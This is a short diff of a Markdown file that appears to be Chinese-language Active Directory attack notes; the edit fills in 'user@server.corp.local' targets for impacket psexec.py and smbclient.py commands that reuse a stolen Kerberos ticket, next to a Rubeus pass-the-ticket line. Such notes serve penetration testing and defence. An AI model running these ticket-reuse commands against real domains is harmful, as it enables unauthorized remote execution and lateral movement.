@@ -49,8 +49,8 @@ Rubeus.exe ptt /ticket:base64ticket
 
 # impacket (Linux，用ccache)
 export KRB5CCNAME=user.ccache
-psexec.py -k -no-pass corp.local/<EMAIL-REDACTED>
-smbclient.py -k -no-pass corp.local/<EMAIL-REDACTED>
+psexec.py -k -no-pass corp.local/user@server.corp.local
+smbclient.py -k -no-pass corp.local/user@server.corp.local
 ```
 
 ### 6.3 Overpass-the-Hash
